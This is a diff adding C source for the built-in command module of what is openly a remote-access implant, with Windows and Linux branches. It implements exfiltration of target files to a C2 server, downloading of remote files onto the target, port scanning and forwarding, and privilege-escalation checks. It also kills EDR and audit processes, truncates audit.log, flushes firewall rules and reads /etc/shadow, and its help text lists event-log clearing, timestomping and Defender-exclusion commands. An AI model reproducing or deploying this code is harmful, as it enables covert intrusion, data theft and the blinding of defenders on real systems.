+        WINHTTP_HEADER_NAME_BY_INDEX, &status, &status_sz, WINHTTP_NO_HEADER_INDEX);
+    if (status != 200) {
+        WinHttpCloseHandle(hReq); WinHttpCloseHandle(hConn); WinHttpCloseHandle(hSess);
+        bt_emit_fmt(emit, "[!] Server returned HTTP %lu\r\n", status);
+        return;
+    }
+
+    /* open dest file */
+    HANDLE hf = CreateFileA(dest, GENERIC_WRITE, 0, NULL,
+                            CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hf == INVALID_HANDLE_VALUE) {
+        WinHttpCloseHandle(hReq); WinHttpCloseHandle(hConn); WinHttpCloseHandle(hSess);
+        bt_emit_fmt(emit, "[!] Cannot create file: %s (err=%lu)\r\n", dest, GetLastError());
+        return;
+    }
+
+    /* stream download in 64 KB chunks */
+    unsigned char chunk[65536];
+    DWORD avail = 0, nread = 0, total = 0;
+    while (WinHttpQueryDataAvailable(hReq, &avail) && avail > 0) {
+        DWORD to_read = avail > sizeof(chunk) ? sizeof(chunk) : avail;
+        if (!WinHttpReadData(hReq, chunk, to_read, &nread) || nread == 0) break;
+        DWORD written = 0;
+        WriteFile(hf, chunk, nread, &written, NULL);
+        total += written;
+    }
+
+    CloseHandle(hf);
+    WinHttpCloseHandle(hReq);
+    WinHttpCloseHandle(hConn);
+    WinHttpCloseHandle(hSess);
+
+    if (total == 0) {
+        DeleteFileA(dest);
+        bt_emit_str(emit, "[!] Zero bytes received\r\n");
+        return;
+    }
+    bt_emit_fmt(emit, "[+] Saved %lu bytes -> %s\r\n", total, dest);
+}
+
+/* ── pull (exfil file to C2) ────────────────────────────────────── */
+
+static void bt_pull(bt_emit_fn emit, const char *path) {
+    if (!path || !path[0]) {
+        bt_emit_str(emit, "[!] Usage: !pull <path>\r\n");
+        return;
+    }
+    /* FILE_SHARE_READ|WRITE|DELETE lets us read files held open by other processes */
+    HANDLE h = CreateFileA(path, GENERIC_READ,
+                           FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+                           NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (h == INVALID_HANDLE_VALUE) {
+        bt_emit_fmt(emit, "[!] Cannot open %s (err=%lu)\r\n", path, GetLastError());
+        return;
+    }
+    LARGE_INTEGER fsz_li;
+    if (!GetFileSizeEx(h, &fsz_li) || fsz_li.QuadPart <= 0 ||
+            fsz_li.QuadPart > 100LL * 1024 * 1024) {
+        CloseHandle(h);
+        bt_emit_str(emit, "[!] File empty or exceeds 100 MB limit\r\n");
+        return;
+    }
+    DWORD fsz = (DWORD)fsz_li.QuadPart;
+    size_t pathlen = strlen(path);
+    char *buf = (char *)malloc(pathlen + 1 + (size_t)fsz);
+    if (!buf) { CloseHandle(h); bt_emit_str(emit, "[!] malloc failed\r\n"); return; }
+    memcpy(buf, path, pathlen);
+    buf[pathlen] = '\n';
+    DWORD nread = 0;
+    ReadFile(h, buf + pathlen + 1, fsz, &nread, NULL);
+    CloseHandle(h);
+    if (nread == 0) { free(buf); bt_emit_str(emit, "[!] Read 0 bytes\r\n"); return; }
+    c2_exfil("FILE", buf, (int)(pathlen + 1 + nread));
+    free(buf);
+    bt_emit_fmt(emit, "[+] Sent %lu bytes from %s\r\n", nread, path);
+}
+
+/* ── help ────────────────────────────────────────────────────────── */
+
+static void bt_help(bt_emit_fn emit) {
+    bt_emit_str(emit,
+        "Built-in tools (prefix with !):\r\n"
+        "\r\n"
+        "  NETWORK\r\n"
+        "    !scan arp                ARP sweep local subnets\r\n"
+        "    !scan <ip/cidr> [ports]  TCP port scan\r\n"
+        "\r\n"
+        "  PORT FORWARD\r\n"
+        "    !portfwd add <l> <h> <r> Forward local:l -> host:r\r\n"
+        "    !portfwd list            List active forwards\r\n"
+        "    !portfwd del <id>        Remove forward\r\n"
+        "\r\n"
+        "  REGISTRY\r\n"
+        "    !reg query <key> [val]   Read registry\r\n"
+        "    !reg set <k> <v> <t> <d> Write value (REG_SZ/REG_DWORD)\r\n"
+        "    !reg del <key> [val]     Delete key/value\r\n"
+        "\r\n"
+        "  EDR\r\n"
+        "    !edr list                Detect security products\r\n"
+        "    !edr blind               Disable ETW/AMSI/Sysmon/Defender\r\n"
+        "                             [!] HIGH chance of Tamper Protection detection\r\n"
+        "\r\n"
+        "  ANTI-FORENSICS\r\n"
+        "    !timestomp <f> <ref|date>  Modify file timestamps ($SI ChangeTime)\r\n"
+        "    !evtlog list               List event log channels\r\n"
+        "    !evtlog clear <channel>    Clear event log channel\r\n"
+        "    !evtlog threadkill         Kill EventLog threads (Phant0m)\r\n"
+        "    !forensic prefetch [name]  Clean prefetch files\r\n"
+        "    !forensic shimcache [name] Wipe ShimCache entries\r\n"
+        "    !forensic amcache [name]   Clean AmCache entries\r\n"
+        "    !forensic bam [name]       Clean BAM entries\r\n"
+        "    !forensic all [name]       Clean all forensic artifacts\r\n"
+        "\r\n"
+        "  DEFENDER\r\n"
+        "    !defender status           Show Defender status & exclusions\r\n"
+        "    !defender add_excl <val>   Add Defender exclusion (path/process/ext)\r\n"
+        "    !defender del_excl <val>   Remove Defender exclusion\r\n"
+        "\r\n"
+        "  FETCH\r\n"
+        "    !fetch <url> [dest]      Download URL to target disk\r\n"
+        "                             dest defaults to %%TEMP%%\\<filename>\r\n"
+        "\r\n"
+        "  PULL\r\n"
+        "    !pull <path>             Exfil file from target to C2\r\n"
+        "                             Reads locked files (open handles OK)\r\n"
+        "                             Max 100 MB\r\n"
+        "\r\n"
+        "  !help                      This message\r\n"
+    );
+}
+
+/* ── dispatch ────────────────────────────────────────────────────── */
+
+int bt_dispatch(const char *line, bt_emit_fn emit) {
+    if (!line || line[0] != '!') return 0;
+    const char *cmd = line + 1;
+
+    if (starts(cmd, "help"))     { bt_help(emit); return 1; }
+
+    /* scan */
+    if (starts(cmd, "scan arp"))       { bt_scan_arp(emit); return 1; }
+    if (starts(cmd, "scan "))          { bt_scan_tcp(emit, skip_ws(cmd + 5)); return 1; }
+
+    /* portfwd */
+    if (starts(cmd, "portfwd add "))   { bt_portfwd_add(emit, skip_ws(cmd + 12)); return 1; }
+    if (starts(cmd, "portfwd list"))   { bt_portfwd_list(emit); return 1; }
+    if (starts(cmd, "portfwd del "))   { bt_portfwd_del(emit, atoi(skip_ws(cmd + 12))); return 1; }
+
+    /* reg */
+    if (starts(cmd, "reg query "))     { bt_reg_query(emit, skip_ws(cmd + 10)); return 1; }
+    if (starts(cmd, "reg set "))       { bt_reg_set(emit, skip_ws(cmd + 8)); return 1; }
+    if (starts(cmd, "reg del "))       { bt_reg_del(emit, skip_ws(cmd + 8)); return 1; }
+
+    /* edr */
+    if (starts(cmd, "edr list"))       { bt_edr_list(emit); return 1; }
+    if (starts(cmd, "edr blind"))      { bt_edr_blind(emit); return 1; }
+
+    /* anti-forensics */
+    if (starts(cmd, "timestomp "))     { bt_timestomp(emit, skip_ws(cmd + 10)); return 1; }
+    if (starts(cmd, "timestomp"))      { bt_timestomp(emit, NULL); return 1; }
+    if (starts(cmd, "evtlog "))        { bt_evtlog(emit, skip_ws(cmd + 7)); return 1; }
+    if (starts(cmd, "evtlog"))         { bt_evtlog(emit, NULL); return 1; }
+    if (starts(cmd, "forensic "))      { bt_forensic(emit, skip_ws(cmd + 9)); return 1; }
+    if (starts(cmd, "forensic"))       { bt_forensic(emit, NULL); return 1; }
+
+    /* defender */
+    if (starts(cmd, "defender "))      { bt_defender(emit, skip_ws(cmd + 9)); return 1; }
+    if (starts(cmd, "defender"))       { bt_defender(emit, NULL); return 1; }
+
+    /* fetch */
+    if (starts(cmd, "fetch "))         { bt_fetch(emit, skip_ws(cmd + 6)); return 1; }
+    if (starts(cmd, "fetch"))          { bt_fetch(emit, NULL); return 1; }
+
+    /* pull */
+    if (starts(cmd, "pull "))          { bt_pull(emit, skip_ws(cmd + 5)); return 1; }
+    if (starts(cmd, "pull"))           { bt_pull(emit, NULL); return 1; }
+
+    bt_emit_fmt(emit, "[!] Unknown command: %s\r\nType !help for commands\r\n", line);
+    return 1;
+}
+
+#else /* Linux */
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <stdarg.h>
+#include <ctype.h>
+#include <unistd.h>
+#include <fcntl.h>
+#include <errno.h>
+#include <signal.h>
+#include <dirent.h>
+#include <pthread.h>
+#include <sys/types.h>
+#include <sys/socket.h>
+#include <sys/select.h>
+#include <sys/stat.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <netdb.h>
+#include <grp.h>
+#include <pwd.h>
+#include <utmp.h>
+
+/* ── emit helpers ── */
+
+void bt_emit_str(bt_emit_fn emit, const char *s) {
+    if (s && emit) emit(s, (int)strlen(s));
+}
+void bt_emit_fmt(bt_emit_fn emit, const char *fmt, ...) {
+    char buf[2048]; va_list ap;
+    va_start(ap, fmt); vsnprintf(buf, sizeof(buf), fmt, ap); va_end(ap);
+    bt_emit_str(emit, buf);
+}
+static int starts(const char *s, const char *p) { return strncmp(s, p, strlen(p)) == 0; }
+static const char *skip_ws(const char *s) { while (*s == ' ' || *s == '\t') s++; return s; }
+
+/* ── ARP scan (passive — reads /proc/net/arp) ── */
+
+static void bt_scan_arp(bt_emit_fn emit) {
+    bt_emit_str(emit, "[*] ARP cache:\n");
+    FILE *f = fopen("/proc/net/arp", "r");
+    if (!f) { bt_emit_str(emit, "[!] /proc/net/arp unavailable\n"); return; }
+    char line[256]; fgets(line, sizeof(line), f); /* skip header */
+    int n = 0;
+    while (fgets(line, sizeof(line), f)) {
+        char ip[64], hw[16], flags[16], mac[64], mask[16], dev[32];
+        if (sscanf(line, "%63s %15s %15s %63s %15s %31s",
+                   ip, hw, flags, mac, mask, dev) < 6) continue;
+        if (strtol(flags, NULL, 16) & 0x2) { /* ATF_COM */
+            bt_emit_fmt(emit, "  %-16s  %-19s  %s\n", ip, mac, dev);
+            n++;
+        }
+    }
+    fclose(f);
+    bt_emit_fmt(emit, "[*] %d host(s)\n", n);
+}
+
+/* ── TCP port scanner ── */
+
+static void bt_parse_ports(const char *s, int *out, int *n, int max) {
+    *n = 0;
+    char buf[512]; strncpy(buf, s, 511); buf[511] = '\0';
+    for (char *tok = strtok(buf, ","); tok && *n < max; tok = strtok(NULL, ",")) {
+        int lo, hi;
+        if (sscanf(tok, "%d-%d", &lo, &hi) == 2) {
+            for (int p = lo; p <= hi && *n < max; p++) out[(*n)++] = p;
+        } else if (sscanf(tok, "%d", &lo) == 1) {
+            out[(*n)++] = lo;
+        }
+    }
+}
+
+static int bt_expand_cidr(const char *s, uint32_t *hosts, int max) {
+    char buf[64]; strncpy(buf, s, 63); buf[63] = '\0';
+    char *slash = strchr(buf, '/'); int prefix = 32, n = 0;
+    if (slash) { *slash = '\0'; prefix = atoi(slash + 1); }
+    struct in_addr a; if (!inet_aton(buf, &a)) return 0;
+    uint32_t net  = ntohl(a.s_addr);
+    uint32_t mask = prefix ? (~0u << (32 - prefix)) : 0u;
+    uint32_t lo   = (net & mask) + 1;
+    uint32_t hi   = (net | ~mask) - 1;
+    for (uint32_t h = lo; h <= hi && n < max; h++) hosts[n++] = h;
+    return n;
+}
+
+static void bt_scan_tcp(bt_emit_fn emit, const char *args) {
+    char tgt[256] = "", ports_s[512] = "22,80,443,3306,3389,5432,8080,8443";
+    sscanf(args, "%255s %511[^\n]", tgt, ports_s);
+    if (!tgt[0]) { bt_emit_str(emit, "Usage: !scan <ip|cidr> [ports]\n"); return; }
+
+    int ports[256]; int np = 0;
+    bt_parse_ports(ports_s, ports, &np, 256);
+    if (!np) { bt_emit_str(emit, "[!] No valid ports\n"); return; }
+
+    uint32_t hosts[2048]; int nh;
+    if (strchr(tgt, '/')) {
+        nh = bt_expand_cidr(tgt, hosts, 2048);
+    } else {
+        struct in_addr a;
+        if (!inet_aton(tgt, &a)) { bt_emit_str(emit, "[!] Bad IP\n"); return; }
+        hosts[0] = ntohl(a.s_addr); nh = 1;
+    }
+
+    bt_emit_fmt(emit, "[*] Scanning %d host(s) x %d port(s)...\n", nh, np);
+    int open_count = 0;
+    for (int hi = 0; hi < nh; hi++) {
+        struct in_addr ia; ia.s_addr = htonl(hosts[hi]);
+        for (int pi = 0; pi < np; pi++) {
+            int fd = socket(AF_INET, SOCK_STREAM, 0); if (fd < 0) continue;
+            fcntl(fd, F_SETFL, O_NONBLOCK);
+            struct sockaddr_in sa = {0};
+            sa.sin_family = AF_INET; sa.sin_addr = ia;
+            sa.sin_port = htons((uint16_t)ports[pi]);
+            connect(fd, (struct sockaddr *)&sa, sizeof(sa));
+            fd_set w; FD_ZERO(&w); FD_SET(fd, &w);
+            struct timeval tv = {0, 300000};
+            if (select(fd + 1, NULL, &w, NULL, &tv) > 0) {
+                int e = 0; socklen_t el = sizeof(e);
+                getsockopt(fd, SOL_SOCKET, SO_ERROR, &e, &el);
+                if (!e) {
+                    bt_emit_fmt(emit, "  %s:%d OPEN\n", inet_ntoa(ia), ports[pi]);
+                    open_count++;
+                }
+            }
+            close(fd);
+        }
+    }
+    bt_emit_fmt(emit, "[*] %d open port(s)\n", open_count);
+}
+
+/* ── port forwarding ── */
+
+#define BT_PF_MAX 8
+typedef struct {
+    int      id, lport, rport;
+    char     rhost[64];
+    int      lfd;
+    volatile int running;
+    pthread_t thr;
+} BtPF;
+static BtPF   g_pf[BT_PF_MAX];
+static int    g_pf_next = 1;
+
+static void pf_relay_conn(int cfd, const char *rhost, int rport) {
+    struct addrinfo hints = {0}, *res;
+    hints.ai_family = AF_INET; hints.ai_socktype = SOCK_STREAM;
+    char rport_s[8]; snprintf(rport_s, sizeof(rport_s), "%d", rport);
+    if (getaddrinfo(rhost, rport_s, &hints, &res) != 0) { close(cfd); return; }
+    int rfd = socket(res->ai_family, res->ai_socktype, 0);
+    if (rfd < 0 || connect(rfd, res->ai_addr, res->ai_addrlen) != 0) {
+        freeaddrinfo(res); if (rfd >= 0) close(rfd); close(cfd); return;
+    }
+    freeaddrinfo(res);
+    char buf[4096];
+    for (;;) {
+        fd_set r; FD_ZERO(&r); FD_SET(cfd, &r); FD_SET(rfd, &r);
+        int mx = cfd > rfd ? cfd : rfd;
+        struct timeval tv = {5, 0};
+        if (select(mx + 1, &r, NULL, NULL, &tv) <= 0) break;
+        if (FD_ISSET(cfd, &r)) {
+            ssize_t n = recv(cfd, buf, sizeof(buf), 0); if (n <= 0) break;
+            if (send(rfd, buf, (size_t)n, 0) <= 0) break;
+        }
+        if (FD_ISSET(rfd, &r)) {
+            ssize_t n = recv(rfd, buf, sizeof(buf), 0); if (n <= 0) break;
+            if (send(cfd, buf, (size_t)n, 0) <= 0) break;
+        }
+    }
+    close(rfd); close(cfd);
+}
+
+static void *pf_thread(void *arg) {
+    BtPF *pf = (BtPF *)arg;
+    while (pf->running) {
+        struct sockaddr_in ca; socklen_t cl = sizeof(ca);
+        int cfd = accept(pf->lfd, (struct sockaddr *)&ca, &cl);
+        if (cfd < 0) { if (pf->running) usleep(50000); continue; }
+        pf_relay_conn(cfd, pf->rhost, pf->rport);
+    }
+    return NULL;
+}
+
+static void bt_portfwd_add(bt_emit_fn emit, const char *args) {
+    int lp = 0, rp = 0; char rh[64] = "";
+    if (sscanf(args, "%d %63s %d", &lp, rh, &rp) < 3 || !lp || !rp) {
+        bt_emit_str(emit, "Usage: !portfwd add <lport> <rhost> <rport>\n"); return;
+    }
+    int slot = -1;
+    for (int i = 0; i < BT_PF_MAX; i++) if (!g_pf[i].running) { slot = i; break; }
+    if (slot < 0) { bt_emit_str(emit, "[!] Max forwards reached\n"); return; }
+
+    int lfd = socket(AF_INET, SOCK_STREAM, 0);
+    if (lfd < 0) { bt_emit_str(emit, "[!] socket() failed\n"); return; }
+    int one = 1; setsockopt(lfd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
+    struct sockaddr_in sa = {0};
+    sa.sin_family = AF_INET; sa.sin_addr.s_addr = INADDR_ANY;
+    sa.sin_port = htons((uint16_t)lp);
+    if (bind(lfd, (struct sockaddr *)&sa, sizeof(sa)) != 0 || listen(lfd, 4) != 0) {
+        bt_emit_fmt(emit, "[!] bind/listen: %s\n", strerror(errno));
+        close(lfd); return;
+    }
+    BtPF *pf = &g_pf[slot];
+    pf->id = g_pf_next++; pf->lport = lp; pf->rport = rp;
+    strncpy(pf->rhost, rh, sizeof(pf->rhost) - 1);
+    pf->lfd = lfd; pf->running = 1;
+    pthread_create(&pf->thr, NULL, pf_thread, pf);
+    bt_emit_fmt(emit, "[+] Forward #%d: 0.0.0.0:%d -> %s:%d\n", pf->id, lp, rh, rp);
+}
+
+static void bt_portfwd_list(bt_emit_fn emit) {
+    int any = 0;
+    for (int i = 0; i < BT_PF_MAX; i++) {
+        if (g_pf[i].running) {
+            bt_emit_fmt(emit, "  #%d  0.0.0.0:%d -> %s:%d\n",
+                g_pf[i].id, g_pf[i].lport, g_pf[i].rhost, g_pf[i].rport);
+            any++;
+        }
+    }
+    if (!any) bt_emit_str(emit, "  (no active forwards)\n");
+}
+
+static void bt_portfwd_del(bt_emit_fn emit, int id) {
+    for (int i = 0; i < BT_PF_MAX; i++) {
+        if (g_pf[i].running && g_pf[i].id == id) {
+            g_pf[i].running = 0;
+            shutdown(g_pf[i].lfd, SHUT_RDWR);
+            close(g_pf[i].lfd);
+            pthread_join(g_pf[i].thr, NULL);
+            memset(&g_pf[i], 0, sizeof(g_pf[i]));
+            bt_emit_fmt(emit, "[+] Removed forward #%d\n", id);
+            return;
+        }
+    }
+    bt_emit_fmt(emit, "[!] No forward with id %d\n", id);
+}
+
+/* ── EDR blind ── */
+
+static const char *kLinuxEDR[] = {
+    "falcon-sensor", "falcond", "falconhoseclient",
+    "cb-sensor", "carbonblackd", "cbdaemon",
+    "osqueryd", "osquery",
+    "sysdig", "falco",
+    "ossec", "ossec-agent", "wazuh-agent", "wazuhd",
+    "cylancesvc", "cyoptics",
+    "sav", "savd",
+    "elastic-agent", "filebeat",
+    "auditd",
+    NULL
+};
+
+static void bt_edr_blind(bt_emit_fn emit) {
+    bt_emit_str(emit, "[*] Scanning for EDR processes...\n");
+    int killed = 0;
+    DIR *pd = opendir("/proc");
+    if (pd) {
+        struct dirent *de;
+        while ((de = readdir(pd))) {
+            if (!isdigit((unsigned char)de->d_name[0])) continue;
+            char comm[64] = "", path[128];
+            snprintf(path, sizeof(path), "/proc/%s/comm", de->d_name);
+            FILE *cf = fopen(path, "r");
+            if (cf) { fgets(comm, sizeof(comm), cf); fclose(cf); }
+            for (char *p = comm; *p; p++) if (*p == '\n') { *p = '\0'; break; }
+            for (int i = 0; kLinuxEDR[i]; i++) {
+                if (strcmp(comm, kLinuxEDR[i]) == 0) {
+                    pid_t pid = (pid_t)atoi(de->d_name);
+                    if (kill(pid, SIGKILL) == 0) {
+                        bt_emit_fmt(emit, "[+] Killed %s (pid %d)\n", comm, (int)pid);
+                        killed++;
+                    }
+                    break;
+                }
+            }
+        }
+        closedir(pd);
+    }
+    static const char *svcs[] = {
+        "falcon-sensor", "cb-sensor", "osqueryd", "falco",
+        "ossec", "wazuh-agent", "elastic-agent", "auditd", NULL
+    };
+    for (int i = 0; svcs[i]; i++) {
+        char cmd[256];
+        snprintf(cmd, sizeof(cmd),
+            "systemctl stop '%s' 2>/dev/null; service '%s' stop 2>/dev/null",
+            svcs[i], svcs[i]);
+        system(cmd);
+    }
+    /* truncate audit log */
+    int afd = open("/var/log/audit/audit.log", O_WRONLY | O_TRUNC);
+    if (afd >= 0) { close(afd); bt_emit_str(emit, "[+] Truncated audit.log\n"); }
+    bt_emit_fmt(emit, "[*] Done: %d process(es) killed\n", killed);
+}
+
+/* ── privesc check ── */
+
+static void bt_popen_emit(bt_emit_fn emit, const char *cmd, int maxlines) {
+    FILE *p = popen(cmd, "r");
+    if (!p) return;
+    char line[512]; int n = 0;
+    while (n++ < maxlines && fgets(line, sizeof(line), p)) bt_emit_str(emit, line);
+    pclose(p);
+}
+
+static void bt_privesc_check(bt_emit_fn emit) {
+    bt_emit_str(emit, "[*] SUID binaries:\n");
+    bt_popen_emit(emit, "find / -perm -4000 -type f 2>/dev/null", 80);
+
+    bt_emit_str(emit, "\n[*] sudo privileges:\n");
+    bt_popen_emit(emit, "sudo -n -l 2>&1", 40);
+
+    bt_emit_str(emit, "\n[*] Cron directories:\n");
+    bt_popen_emit(emit, "ls -la /etc/cron* /var/spool/cron/crontabs 2>/dev/null", 20);
+
+    bt_emit_str(emit, "\n[*] File capabilities:\n");
+    bt_popen_emit(emit, "getcap -r / 2>/dev/null", 40);
+
+    if (access("/etc/passwd", W_OK) == 0)
+        bt_emit_str(emit, "\n[!] /etc/passwd is WRITABLE\n");
+
+    struct stat st;
+    if (stat("/etc/sudoers", &st) == 0 && (st.st_mode & S_IWOTH))
+        bt_emit_str(emit, "[!] /etc/sudoers is world-writable\n");
+
+    bt_emit_str(emit, "\n[*] Current identity:\n");
+    bt_popen_emit(emit, "id", 4);
+
+    bt_emit_str(emit, "\n[*] Writable /etc/cron.d or /etc/cron.hourly:\n");
+    bt_popen_emit(emit,
+        "find /etc/cron.d /etc/cron.hourly /etc/cron.daily /var/spool/cron "
+        "-writable 2>/dev/null", 20);
+}
+
+/* ── firewall ── */
+
+static void bt_firewall(bt_emit_fn emit, const char *args) {
+    if (!args || !args[0] || strcmp(args, "list") == 0) {
+        bt_emit_str(emit, "[*] iptables:\n");
+        bt_popen_emit(emit, "iptables-save 2>/dev/null || iptables -L -n -v 2>/dev/null", 200);
+        bt_emit_str(emit, "\n[*] nftables:\n");
+        bt_popen_emit(emit, "nft list ruleset 2>/dev/null", 100);
+        return;
+    }
+    if (strcmp(args, "flush") == 0) {
+        system("iptables -F 2>/dev/null; iptables -X 2>/dev/null; "
+               "ip6tables -F 2>/dev/null; nft flush ruleset 2>/dev/null");
+        bt_emit_str(emit, "[+] Flushed all rules\n");
+        return;
+    }
+    if (starts(args, "block ")) {
+        const char *ip = skip_ws(args + 6);
+        char cmd[256];
+        snprintf(cmd, sizeof(cmd),
+            "iptables -A INPUT -s '%s' -j DROP 2>/dev/null; "
+            "iptables -A OUTPUT -d '%s' -j DROP 2>/dev/null", ip, ip);
+        system(cmd);
+        bt_emit_fmt(emit, "[+] Blocked %s\n", ip);
+        return;
+    }
+    if (starts(args, "allow ")) {
+        /* allow [tcp|udp/]<port>  — default tcp */
+        const char *spec = skip_ws(args + 6);
+        char proto[8] = "tcp"; int port = 0;
+        if (strchr(spec, '/')) sscanf(spec, "%7[^/]/%d", proto, &port);
+        else port = atoi(spec);
+        if (!port) { bt_emit_str(emit, "Usage: !firewall allow [tcp|udp/]<port>\n"); return; }
+        char cmd[256];
+        snprintf(cmd, sizeof(cmd),
+            "iptables -A INPUT -p '%s' --dport %d -j ACCEPT 2>/dev/null", proto, port);
+        system(cmd);
+        bt_emit_fmt(emit, "[+] Allowed %s/%d\n", proto, port);
+        return;
+    }
+    /* raw iptables rule */
+    char cmd[512];
+    snprintf(cmd, sizeof(cmd), "iptables %s 2>&1", args);
+    bt_popen_emit(emit, cmd, 20);
+}
+
+/* ── users ── */
+
+static void bt_users(bt_emit_fn emit) {
+    bt_emit_str(emit, "[*] Local users:\n");
+    setpwent();
+    struct passwd *pw;
+    while ((pw = getpwent())) {
+        if (pw->pw_uid == 0 || pw->pw_uid >= 1000) {
+            bt_emit_fmt(emit, "  %-20s uid=%-6d home=%s\n",
+                pw->pw_name, (int)pw->pw_uid, pw->pw_dir);
+        }
+    }
+    endpwent();
+
+    bt_emit_str(emit, "\n[*] Logged-in sessions:\n");
+    setutent();
+    struct utmp *ut; int logged = 0;
+    while ((ut = getutent())) {
+        if (ut->ut_type == USER_PROCESS) {
+            char ip[32] = "";
+            if (ut->ut_addr_v6[0]) {
+                struct in_addr a; a.s_addr = (uint32_t)ut->ut_addr_v6[0];
+                snprintf(ip, sizeof(ip), " [%s]", inet_ntoa(a));
+            }
+            bt_emit_fmt(emit, "  %-12s  %-10s%s\n", ut->ut_user, ut->ut_line, ip);
+            logged++;
+        }
+    }
+    endutent();
+    if (!logged) bt_emit_str(emit, "  (none)\n");
+
+    bt_emit_str(emit, "\n[*] sudo/wheel/admin group members:\n");
+    static const char *gnames[] = {"sudo", "wheel", "admin", NULL};
+    for (int i = 0; gnames[i]; i++) {
+        struct group *gr = getgrnam(gnames[i]);
+        if (!gr || !gr->gr_mem || !gr->gr_mem[0]) continue;
+        bt_emit_fmt(emit, "  [%s]", gnames[i]);
+        for (int j = 0; gr->gr_mem[j]; j++) bt_emit_fmt(emit, " %s", gr->gr_mem[j]);
+        bt_emit_str(emit, "\n");
+    }
+
+    bt_emit_str(emit, "\n[*] NOPASSWD sudoers:\n");
+    bt_popen_emit(emit,
+        "grep -h NOPASSWD /etc/sudoers /etc/sudoers.d/* 2>/dev/null | grep -v '^#'", 20);
+
+    bt_emit_str(emit, "\n[*] Shadow (empty/locked):\n");
+    FILE *sf = fopen("/etc/shadow", "r");
+    if (sf) {
+        char sline[512];
+        while (fgets(sline, sizeof(sline), sf)) {
+            char user[64] = "", hash[256] = "";
+            if (sscanf(sline, "%63[^:]:%255[^:]", user, hash) < 2) continue;
+            if (hash[0] == '\0')
+                bt_emit_fmt(emit, "  %s: empty password\n", user);
+        }
+        fclose(sf);
+    } else {
+        bt_emit_str(emit, "  (no access to /etc/shadow)\n");
+    }
+}
+
+/* ── pull (exfil file to C2) ── */
+
+static void bt_pull(bt_emit_fn emit, const char *path) {
+    if (!path || !path[0]) {
+        bt_emit_str(emit, "[!] Usage: !pull <path>\n");
+        return;
+    }
+    FILE *f = fopen(path, "rb");
+    if (!f) {
+        bt_emit_fmt(emit, "[!] Cannot open %s\n", path);
+        return;
+    }
+    fseek(f, 0, SEEK_END);
+    long fsz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    if (fsz <= 0 || fsz > 100L * 1024 * 1024) {
+        fclose(f);
+        bt_emit_str(emit, "[!] File empty or exceeds 100 MB limit\n");
+        return;
+    }
+    size_t pathlen = strlen(path);
+    char *buf = (char *)malloc(pathlen + 1 + (size_t)fsz);
+    if (!buf) { fclose(f); bt_emit_str(emit, "[!] malloc failed\n"); return; }
+    memcpy(buf, path, pathlen);
+    buf[pathlen] = '\n';
+    size_t nread = fread(buf + pathlen + 1, 1, (size_t)fsz, f);
+    fclose(f);
+    if (nread == 0) { free(buf); bt_emit_str(emit, "[!] Read 0 bytes\n"); return; }
+    c2_exfil("FILE", buf, (int)(pathlen + 1 + nread));
+    free(buf);
+    bt_emit_fmt(emit, "[+] Sent %zu bytes from %s\n", nread, path);
+}
+
+/* ── help ── */
+
+static void bt_help(bt_emit_fn emit) {
+    bt_emit_str(emit,
+        "Linux builtins (prefix with !):\n"
+        "  scan arp                         ARP cache dump\n"
+        "  scan <ip|cidr> [ports]           TCP port scan\n"
+        "  portfwd add <lp> <rh> <rp>      TCP port forward\n"
+        "  portfwd list                     active forwards\n"
+        "  portfwd del <id>                 remove forward\n"
+        "  edr blind                        kill EDR processes\n"
+        "  privesc                          check privesc vectors\n"
+        "  firewall [list|flush|block <ip>|allow [proto/]<port>|<raw rule>]\n"
+        "  users                            users, sessions, sudo\n"
+        "  pull <path>                      exfil file to C2 (max 100 MB)\n"
+    );
+}
+
+/* ── dispatch ── */
+
+int bt_dispatch(const char *line, bt_emit_fn emit) {
+    if (!line || line[0] != '!') return 0;
+    const char *cmd = line + 1;
+
+    if (starts(cmd, "help"))           { bt_help(emit); return 1; }
+    if (starts(cmd, "scan arp"))       { bt_scan_arp(emit); return 1; }
+    if (starts(cmd, "scan "))          { bt_scan_tcp(emit, skip_ws(cmd + 5)); return 1; }
+    if (starts(cmd, "portfwd add "))   { bt_portfwd_add(emit, skip_ws(cmd + 12)); return 1; }
+    if (starts(cmd, "portfwd list"))   { bt_portfwd_list(emit); return 1; }
+    if (starts(cmd, "portfwd del "))   { bt_portfwd_del(emit, atoi(skip_ws(cmd + 12))); return 1; }
+    if (starts(cmd, "edr blind"))      { bt_edr_blind(emit); return 1; }
+    if (starts(cmd, "privesc"))        { bt_privesc_check(emit); return 1; }
+    if (starts(cmd, "firewall "))      { bt_firewall(emit, skip_ws(cmd + 9)); return 1; }
+    if (starts(cmd, "firewall"))       { bt_firewall(emit, "list"); return 1; }
+    if (starts(cmd, "users"))          { bt_users(emit); return 1; }
+    if (starts(cmd, "pull "))          { bt_pull(emit, skip_ws(cmd + 5)); return 1; }
+    if (starts(cmd, "pull"))           { bt_pull(emit, NULL); return 1; }
+
+    bt_emit_fmt(emit, "[!] Unknown: %s\nType !help for commands\n", line);
+    return 1;
+}
+
+#endif /* _WIN32 / Linux */
